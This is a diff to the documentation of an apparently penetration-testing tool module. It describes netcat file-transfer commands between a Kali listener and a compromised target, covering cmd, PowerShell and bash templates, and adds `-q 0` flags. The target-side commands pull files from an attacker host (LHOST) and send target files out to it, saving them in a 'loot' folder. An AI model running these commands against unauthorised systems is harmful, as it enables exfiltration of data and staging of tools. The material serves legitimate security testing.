@@ -148,9 +148,14 @@ is no picker for it. The Kali-side listener always uses `nc` from PATH.
 
 | Shell | Target command (upload / download) | Notes |
 | --- | --- | --- |
-| `cmd` | `<nc> LHOST PORT > rdir\file` / `<nc> LHOST PORT < rfile` | backslash paths |
-| `powershell` | `cmd /c "<nc> LHOST PORT > ..."` / `cmd /c "<nc> LHOST PORT < ..."` | wrapped in `cmd /c`: PS 5.1 `>` is UTF-16LE Out-File (corrupts binaries) and `<` input redirect is unsupported |
-| `bash` | `<nc> LHOST PORT > rdir/file` / `<nc> LHOST PORT < rfile` | forward slashes |
+| `cmd` | `<nc> LHOST PORT > rdir\file` / `<nc> -q 0 LHOST PORT < rfile` | backslash paths |
+| `powershell` | `cmd /c "<nc> LHOST PORT > ..."` / `cmd /c "<nc> -q 0 LHOST PORT < ..."` | wrapped in `cmd /c`: PS 5.1 `>` is UTF-16LE Out-File (corrupts binaries) and `<` input redirect is unsupported |
+| `bash` | `<nc> LHOST PORT > rdir/file` / `<nc> -q 0 LHOST PORT < rfile` | forward slashes |
+
+The download target command carries `-q 0` because traditional nc does not
+half-close on stdin EOF: without it the sender (and therefore the Kali
+listener) hangs after the transfer. The upload target needs no flag; it exits
+when the Kali listener closes.
 
 Variable resolution, the interactive default-`rdir` confirmation, and the
 required `lhost` follow fast-http-cmdgen. With no `lfile`, the shared core
@@ -164,12 +169,13 @@ is probed in order with a real bind test: 443, 1234, 4444, 8000, 8888, and
 9000-9004; the first free port wins. If all fail, the module reports each
 port's reason and returns 1.
 
-The Kali listener is traditional netcat: `nc -l -p PORT < lfile` (upload) or
-`nc -l -p PORT > outfile` (download), in the foreground until Ctrl-C. Traditional
-nc is full-duplex and does not close after one direction finishes, so the
-operator ends the transfer with Ctrl-C on either side. Upload prints the local
-file's byte count (`wc -c`) before listening; comparing it against the target
-file size verifies a complete transfer.
+The Kali listener is traditional netcat with `-q 0`: `nc -l -p PORT -q 0 < lfile`
+(upload) or `nc -l -p PORT -q 0 > outfile` (download), in the foreground.
+Verified on Kali nc v1.10: upload auto-exits both sides after the file is fully
+sent; download auto-exits both sides once the target's `-q 0` sender quits.
+Ctrl-C aborts at any time. Upload prints the local file's byte count (`wc -c`)
+before listening; comparing it against the target file size verifies a complete
+transfer.
 
 Download lands in `$PWD/ii-loot` (created if missing), overridable with
 `--ldir`. Unlike uploadserver, the nc listener writes one file per invocation,
